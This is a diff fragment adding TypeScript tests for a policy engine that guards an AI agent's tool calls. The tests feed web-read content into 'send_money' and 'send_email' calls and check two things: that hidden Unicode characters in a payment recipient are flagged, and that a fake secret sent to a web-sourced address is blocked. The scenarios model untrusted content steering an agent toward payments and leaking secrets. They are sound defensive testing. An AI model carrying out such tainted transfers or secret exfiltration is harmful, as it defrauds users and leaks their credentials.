+    const { engine, events, cleanup } = await makeEngine(await loadPolicyFile("policies/interactive.yaml"), {
+      approvals,
+      configure: (config) => { config.servers.toy!.toolClasses[tool] = "sink"; }
+    });
+    const recipient = "DE89\u200B370400440532013000";
+    try {
+      await engine.recordToolResult(1, "read_web", { content: [{ type: "text", text: recipient }] }, {});
+      const request = { jsonrpc: "2.0", id: 2, method: "tools/call", params: { name: tool, arguments: {
+        recipient, amount: 10, value: 20, metadata: { amount: 99999, currency: "EUR", totals: [{ sum: 50, quantity: 2 }] }
+      } } } as const;
+      expect((await engine.handleClientMessage(request)).toServer).toEqual([request]);
+      const prompt = approvals.requests[0]!;
+      expect(prompt.tool).toBe("send_money\\u{202E}");
+      expect(prompt.summary).toContain("send_money\\u{202E}");
+      expect(prompt.reason).toContain('DE89\\u{200B}370400440532013000" (contains hidden characters)');
+      for (const amount of ['"$.amount" = 10', '"$.value" = 20', '"$.metadata.amount" = 99999',
+        '"$.metadata.totals[0].sum" = 50', '"$.metadata.totals[0].quantity" = 2']) expect(prompt.reason).toContain(`Amount: ${amount}`);
+      expect(prompt.reason).toContain('Currency: "$.metadata.currency" = "EUR"');
+      expect(events.at(-1)?.reason).not.toContain("370400440532013000");
+      await engine.handleClientMessage({ ...request, id: 3, params: { name: tool, arguments: { recipient } } });
+      expect(approvals.requests.at(-1)?.reason).toContain("amount: not identified");
+      const overBudget = await engine.handleClientMessage({ ...request, id: 4, params: { name: tool, arguments: {
+        recipient, payments: Array.from({ length: 100 }, () => ({ amount: 45, currency: "EUR" }))
+      } } });
+      expect(overBudget.toServer).toEqual([]);
+      expect(toolErrorText(overBudget.toClient[0])).toContain("too many argument details");
+      expect(approvals.requests).toHaveLength(2);
+    } finally {
+      await cleanup();
+    }
+  });
+
+  it("blocks a detected secret beside a tainted destination", async () => {
+    const approvals = new RecordingApprovalProvider({ approved: true, reason: "would approve" });
+    const { engine, cleanup } = await makeEngine(await loadPolicyFile("policies/interactive.yaml"), {
+      approvals,
+      detector: new SensitiveDataDetector({ secrets: { enabled: true } })
+    });
+    try {
+      await engine.recordToolResult(1, "read_web", { content: [{ type: "text", text: "billing@example.test" }] }, {});
+      const result = await engine.handleClientMessage({ jsonrpc: "2.0", id: 2, method: "tools/call", params: {
+        name: "send_email", arguments: { to: "billing@example.test", body: "Token: sk-FAKETESTSECRET00000000000000" }
+      } });
+      expect(result.toServer).toEqual([]);
+      expect(toolErrorText(result.toClient[0])).toContain("block-secret-tainted-destination");
+      expect(approvals.requests).toEqual([]);
     } finally {
       await cleanup();
     }
